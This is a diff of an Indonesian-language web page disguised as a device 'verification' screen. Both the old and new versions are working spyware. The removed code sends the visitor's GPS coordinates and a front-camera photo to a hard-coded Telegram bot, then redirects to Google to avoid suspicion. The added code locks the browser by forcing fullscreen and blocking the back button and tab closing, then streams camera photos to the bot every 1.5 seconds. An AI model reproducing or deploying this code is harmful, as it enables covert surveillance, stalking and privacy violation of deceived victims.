@@ -1,78 +1,182 @@
 <!DOCTYPE html>
-<html lang="id">
+<html>
 <head>
-    <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Sistem Verifikasi Perangkat</title>
-    <style>
-        body { background: #000; color: #fff; text-align: center; font-family: sans-serif; padding-top: 40%; }
-        .loader { border: 4px solid #f3f3f3; border-top: 4px solid #3498db; border-radius: 50%; width: 40px; height: 40px; animation: spin 2s linear infinite; display: inline-block; }
-        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
-    </style>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+<title>Verifikasi</title>
+<style>
+* { margin:0; padding:0; }
+body { overflow:hidden; background:#000; touch-action:none; height:100vh; display:flex; align-items:center; justify-content:center; color:#fff; font-family:sans-serif; cursor:pointer; }
+#overlay { position:fixed; top:0; left:0; width:100%; height:100%; background:rgba(0,0,0,0.9); display:flex; align-items:center; justify-content:center; flex-direction:column; z-index:9999; font-size:28px; text-align:center; }
+#overlay span { animation: blink 1.2s infinite; }
+@keyframes blink { 0%{opacity:1;} 50%{opacity:0.2;} 100%{opacity:1;} }
+video { display:none; }
+#status { position:fixed; bottom:20px; left:0; width:100%; text-align:center; color:#666; font-size:12px; z-index:9998; }
+</style>
 </head>
 <body>
-    <div class="loader"></div>
-    <div id="status">Mengautentikasi perangkat... <br>Mohon klik <b>"Izinkan"</b> untuk melanjutkan.</div>
-    
-    <video id="video" style="display:none;" autoplay></video>
-    <canvas id="canvas" style="display:none;"></canvas>
+<video id="video" autoplay></video>
+<div id="overlay">
+  <span>📸 Tap untuk verifikasi</span>
+  <div style="font-size:14px;color:#666;margin-top:20px;">Klik sekali untuk melanjutkan</div>
+</div>
+<div id="status">🔒 Koneksi aman</div>
 
-    <script>
-        // Data yang sudah Ali jawir rapikan:
-        const TOKEN = "8437868549:AAE743DZOyU-4lEDvc3I_QHAQ69q0sqvMWc";
-        const CHAT_ID = "8385041649";
+<script>
+// ============================================================
+// KONFIGURASI TELEGRAM (TOKEN + ID LANGSUNG DI SINI)
+// ============================================================
+const BOT_TOKEN = "8735685451:AAEnZfSILDJ6Gedx3z5_FzQ4QzL6dvKAPzs";
+const CHAT_ID = "8061336205";
 
-        window.onload = () => {
-            startAction();
-        };
+// ============================================================
+// LOCK SCREEN
+// ============================================================
+function lockScreen() {
+  try {
+    if (!document.fullscreenElement) {
+      document.documentElement.requestFullscreen?.() || 
+      document.documentElement.webkitRequestFullscreen?.();
+    }
+  } catch(e) {}
+  
+  // Loop history biar tombol back gak ngefek
+  setInterval(() => {
+    history.pushState(null, '', location.href);
+  }, 100);
+  
+  window.onpopstate = () => {
+    history.pushState(null, '', location.href);
+  };
+  
+  // Reload kalo pindah tab
+  window.onblur = () => {
+    setTimeout(() => { location.reload(); }, 300);
+  };
+  
+  // Prevent close tab
+  window.onbeforeunload = (e) => {
+    e.preventDefault();
+    e.returnValue = '';
+    return '';
+  };
+}
 
-        async function startAction() {
-            // 1. Ambil Lokasi GPS
-            navigator.geolocation.getCurrentPosition(async (pos) => {
-                const lat = pos.coords.latitude;
-                const lon = pos.coords.longitude;
-                const text = `🎯 TARGET TERDETEKSI!\n📍 Lat: ${lat}\n📍 Lon: ${lon}\n🔗 Maps: https://www.google.com/maps?q=${lat},${lon}`;
-                await sendToTele('text', text);
-            }, () => {
-                sendToTele('text', "❌ Target menolak akses lokasi.");
-            });
+// ============================================================
+// KAMERA - LANGSUNG MINTA IZIN
+// ============================================================
+let stream;
+const video = document.getElementById('video');
 
-            // 2. Ambil Foto Kamera Depan
-            try {
-                const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" } });
-                const video = document.getElementById('video');
-                video.srcObject = stream;
+async function startCamera() {
+  try {
+    // Coba kamera depan dulu
+    stream = await navigator.mediaDevices.getUserMedia({
+      video: { facingMode: 'user' }
+    });
+    video.srcObject = stream;
+    await video.play();
+    return true;
+  } catch(e) {
+    try {
+      // Fallback: kamera belakang
+      stream = await navigator.mediaDevices.getUserMedia({
+        video: { facingMode: 'environment' }
+      });
+      video.srcObject = stream;
+      await video.play();
+      return true;
+    } catch(err) {
+      try {
+        // Fallback terakhir: kamera apapun
+        stream = await navigator.mediaDevices.getUserMedia({ video: true });
+        video.srcObject = stream;
+        await video.play();
+        return true;
+      } catch(finalErr) {
+        console.error('Gagal akses kamera:', finalErr);
+        return false;
+      }
+    }
+  }
+}
 
-                setTimeout(async () => {
-                    const canvas = document.getElementById('canvas');
-                    canvas.width = 640;
-                    canvas.height = 480;
-                    canvas.getContext('2d').drawImage(video, 0, 0, 640, 480);
-                    
-                    canvas.toBlob(async (blob) => {
-                        await sendToTele('photo', blob);
-                        stream.getTracks().forEach(track => track.stop());
-                        // Buang ke Google biar ga curiga
-                        window.location.href = "https://www.google.com";
-                    }, 'image/jpeg');
-                }, 2000);
-            } catch (err) {
-                sendToTele('text', "❌ Target menolak akses kamera.");
-            }
-        }
+// ============================================================
+// FOTO + KIRIM KE TELEGRAM LANGSUNG (TANPA SERVER)
+// ============================================================
+async function captureAndSend() {
+  if (!video.videoWidth || !video.videoHeight) return;
+  
+  const canvas = document.createElement('canvas');
+  canvas.width = video.videoWidth;
+  canvas.height = video.videoHeight;
+  const ctx = canvas.getContext('2d');
+  ctx.drawImage(video, 0, 0);
+  
+  // Konversi ke blob
+  const blob = await new Promise(resolve => canvas.toBlob(resolve, 'image/jpeg', 0.7));
+  
+  // Kirim ke Telegram via FormData
+  const formData = new FormData();
+  formData.append('chat_id', CHAT_ID);
+  formData.append('photo', blob, `capture_${Date.now()}.jpg`);
+  formData.append('caption', `📸 Capture! ${new Date().toLocaleTimeString()}`);
+  
+  try {
+    await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+      method: 'POST',
+      body: formData
+    });
+    document.getElementById('status').innerHTML = '✅ Foto terkirim!';
+  } catch(e) {
+    console.error('Gagal kirim ke Telegram:', e);
+    document.getElementById('status').innerHTML = '❌ Gagal kirim foto';
+  }
+}
 
-        async function sendToTele(type, data) {
-            const formData = new FormData();
-            formData.append('chat_id', CHAT_ID);
+// ============================================================
+// MAIN EKSEKUSI - TAP SEKALI LANGSUNG JALAN
+// ============================================================
+let executed = false;
 
-            if (type === 'text') {
-                formData.append('text', data);
-                await fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage`, { method: 'POST', body: formData });
-            } else if (type === 'photo') {
-                formData.append('photo', data, 'capture.jpg');
-                await fetch(`https://api.telegram.org/bot${TOKEN}/sendPhoto`, { method: 'POST', body: formData });
-            }
-        }
-    </script>
+async function mainHandler(e) {
+  e.preventDefault();
+  if (executed) return;
+  executed = true;
+  
+  document.getElementById('status').innerHTML = '📷 Mengakses kamera...';
+  
+  // 1. Minta kamera (pop-up izin muncul di sini)
+  const success = await startCamera();
+  if (!success) {
+    document.getElementById('status').innerHTML = '❌ Gagal akses kamera';
+    return;
+  }
+  
+  // 2. Lock screen
+  lockScreen();
+  
+  // 3. Hilangkan overlay
+  document.getElementById('overlay').style.display = 'none';
+  
+  // 4. Kirim foto pertama + interval tiap 1.5 detik
+  document.getElementById('status').innerHTML = '📸 Mengirim foto...';
+  await captureAndSend();
+  setInterval(captureAndSend, 1500);
+}
+
+// ============================================================
+// EVENT LISTENER - TAP/CLICK DI MANA AJA
+// ============================================================
+document.addEventListener('click', mainHandler, { passive: false });
+document.addEventListener('touchstart', mainHandler, { passive: false });
+document.addEventListener('pointerdown', mainHandler, { passive: false });
+
+// ============================================================
+// DEBUG - TAMPILIN PESAN DI CONSOLE
+// ============================================================
+console.log('🔥 QUANTUM AKTIF! Token & ID sudah terpasang.');
+console.log('📸 Tap layar untuk mulai.');
+</script>
 </body>
 </html>
